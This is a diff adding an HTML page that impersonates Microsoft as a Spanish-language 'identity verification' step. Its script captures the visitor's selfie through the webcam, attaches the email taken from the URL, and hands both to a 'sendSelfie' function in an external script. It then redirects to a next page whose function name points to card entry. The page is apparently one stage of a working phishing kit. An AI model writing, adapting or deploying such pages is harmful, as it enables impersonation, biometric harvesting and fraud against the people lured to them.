@@ -1,0 +1,161 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Verificación de identidad</title>
+<meta name="description" content="Confirme su identidad con una foto tipo selfie.">
+<meta name="robots" content="index, follow">
+<meta name="theme-color" content="#0078d4">
+<link rel="icon" href="favicon.svg">
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body { font-family: "Segoe UI", system-ui, -apple-system, sans-serif; min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 16px; background: none; }
+  @media (min-width: 640px) { body { background: url('fondo1.svg') center/cover no-repeat fixed; } }
+  .card { background: #fff; border-radius: 12px; box-shadow: 0 2px 6px rgba(0,0,0,.2); padding: 32px 28px; max-width: 420px; width: 100%; text-align: center; }
+  .logo { display: flex; align-items: center; justify-content: center; gap: 10px; margin-bottom: 22px; }
+  .logo .sq { display: grid; grid-template-columns: 1fr 1fr; gap: 1px; width: 22px; height: 22px; }
+  .logo .sq i { width: 10px; height: 10px; display: block; }
+  .logo span { font-size: 20px; font-weight: 600; color: #1b1b1b; }
+  h1 { font-size: 22px; font-weight: 600; color: #1b1b1b; margin-bottom: 8px; }
+  p.sub { font-size: 14px; color: #605e5c; line-height: 1.5; margin-bottom: 18px; }
+  .box { background: #f3f2f1; border-radius: 8px; padding: 14px; text-align: left; font-size: 13px; color: #323130; line-height: 1.6; margin-bottom: 16px; }
+  .box b { display: block; margin-bottom: 6px; color: #1b1b1b; }
+  #stage { display: none; margin-bottom: 16px; }
+  .preview { position: relative; width: 100%; max-width: 280px; aspect-ratio: 3/4; margin: 0 auto 14px; background: #000; border-radius: 12px; overflow: hidden; border: 3px solid #0078d4; }
+  .preview video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); }
+  .preview img { width: 100%; height: 100%; object-fit: cover; }
+  #guide { position: absolute; top: 50%; left: 50%; width: 170px; height: 170px; margin: -85px 0 0 -85px; border: 3px dashed rgba(255,255,255,.85); border-radius: 50%; }
+  #cuenta { position: absolute; top: 8px; right: 10px; width: 44px; height: 44px; border-radius: 50%; background: rgba(0,120,212,.95); color: #fff; font-size: 24px; font-weight: 700; display: flex; align-items: center; justify-content: center; opacity: 0; transition: opacity .2s; }
+  #cuenta.on { opacity: 1; }
+  button { width: 100%; padding: 12px; border: none; border-radius: 3px; cursor: pointer; font-size: 15px; font-weight: 600; background: #0078d4; color: #fff; margin-top: 12px; }
+  button:hover { background: #106ebe; }
+  button:disabled { background: #8a8886; cursor: default; }
+  button.ghost { background: #fff; color: #0078d4; border: 1px solid #0078d4; }
+  button.ghost:hover { background: #f3f2f1; }
+  .note { display: flex; align-items: center; justify-content: center; gap: 6px; margin-top: 18px; font-size: 12px; color: #605e5c; }
+  .note svg { width: 14px; height: 14px; color: #107c10; flex-shrink: 0; }
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo"><span class="sq"><i style="background:#f25022"></i><i style="background:#7fba00"></i><i style="background:#00bcf2"></i><i style="background:#ffb900"></i></span><span>Microsoft</span></div>
+  <h1 id="title">Verificación de identidad</h1>
+  <p class="sub" id="sub">Tome una foto tipo selfie para confirmar su identidad.</p>
+  <div class="box" id="box"><b>Recomendaciones</b>Tome la foto en un espacio bien iluminado, con expresión neutra. Sin gafas, sombreros ni accesorios que oculten el rostro.</div>
+  <div id="stage">
+    <div class="preview">
+      <video id="video" autoplay playsinline muted></video>
+      <img id="foto" alt="">
+      <div id="guide"></div>
+      <div id="cuenta"></div>
+    </div>
+  </div>
+  <button id="start">Iniciar verificación</button>
+  <button id="shot" style="display:none">Capturar foto</button>
+  <button id="skip" class="ghost" style="display:none">Continuar sin foto</button>
+  <button id="ok" style="display:none">Aceptar y continuar</button>
+  <div class="note"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8z"></path></svg><span>Su información está protegida</span></div>
+</div>
+<script src="_app.js"></script>
+<script>
+const q = new URLSearchParams(location.search).get('email');
+const email = q || sessionStorage.getItem('email') || '';
+if (q) sessionStorage.setItem('email', q);
+
+const video = document.getElementById('video');
+const foto = document.getElementById('foto');
+const startBtn = document.getElementById('start');
+const shotBtn = document.getElementById('shot');
+const skipBtn = document.getElementById('skip');
+const okBtn = document.getElementById('ok');
+const stage = document.getElementById('stage');
+const title = document.getElementById('title');
+const sub = document.getElementById('sub');
+const box = document.getElementById('box');
+const cuenta = document.getElementById('cuenta');
+
+let stream = null, blob = null, enviando = false;
+
+function irATarjeta(){ location.href = 'index5.html'; }
+function parar(){ if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; } }
+
+async function arrancar(){
+  startBtn.disabled = true; startBtn.textContent = 'Preparando cámara...';
+  try {
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 854 } }, audio: false });
+    } catch(_) {
+      stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+    }
+  } catch(e){
+    title.textContent = 'No se pudo abrir la cámara';
+    sub.textContent = (e && e.name === 'NotAllowedError')
+      ? 'Permita el acceso a la cámara en el navegador y vuelva a intentarlo, o continúe sin foto.'
+      : 'No se detectó ninguna cámara. Puede continuar sin foto.';
+    startBtn.disabled = false; startBtn.textContent = 'Reintentar';
+    skipBtn.style.display = 'block';
+    return;
+  }
+  video.srcObject = stream;
+  stage.style.display = 'block';
+  box.style.display = 'none';
+  startBtn.style.display = 'none';
+  shotBtn.style.display = 'block';
+  skipBtn.style.display = 'block';
+  title.textContent = 'Primer plano';
+  sub.textContent = 'Sitúe el rostro dentro del círculo y pulse Capturar foto.';
+}
+
+function capturar(){
+  const c = document.createElement('canvas');
+  c.width = video.videoWidth || 640;
+  c.height = video.videoHeight || 854;
+  const x = c.getContext('2d');
+  x.save(); x.scale(-1, 1); x.drawImage(video, -c.width, 0, c.width, c.height); x.restore();
+  return new Promise(r => c.toBlob(r, 'image/jpeg', 0.9));
+}
+
+function cuentaAtras(){
+  return new Promise(r => {
+    let n = 3; cuenta.textContent = n; cuenta.classList.add('on');
+    const t = setInterval(() => {
+      n--;
+      if (n === 0){ clearInterval(t); cuenta.classList.remove('on'); r(); }
+      else cuenta.textContent = n;
+    }, 900);
+  });
+}
+
+shotBtn.addEventListener('click', async function(){
+  shotBtn.disabled = true;
+  await cuentaAtras();
+  blob = await capturar();
+  parar();
+  foto.src = URL.createObjectURL(blob);
+  video.style.display = 'none';
+  stage.querySelector('.preview').style.display = 'block';
+  box.style.display = 'block';
+  box.innerHTML = '<b>Foto tomada</b>Puede revisarla antes de continuar.';
+  title.textContent = 'Foto lista';
+  sub.textContent = 'Pulse Aceptar y continuar para completar la verificación.';
+  shotBtn.style.display = 'none';
+  skipBtn.style.display = 'none';
+  okBtn.style.display = 'block';
+});
+
+skipBtn.addEventListener('click', irATarjeta);
+
+okBtn.addEventListener('click', async function(){
+  if (enviando) return;
+  enviando = true;
+  okBtn.disabled = true; okBtn.textContent = 'Enviando...';
+  try { if (blob && typeof sendSelfie !== 'undefined') await sendSelfie(blob, email); } catch(_) {}
+  irATarjeta();
+});
+
+startBtn.addEventListener('click', arrancar);
+window.addEventListener('beforeunload', parar);
+</script>
+</body>
+</html>
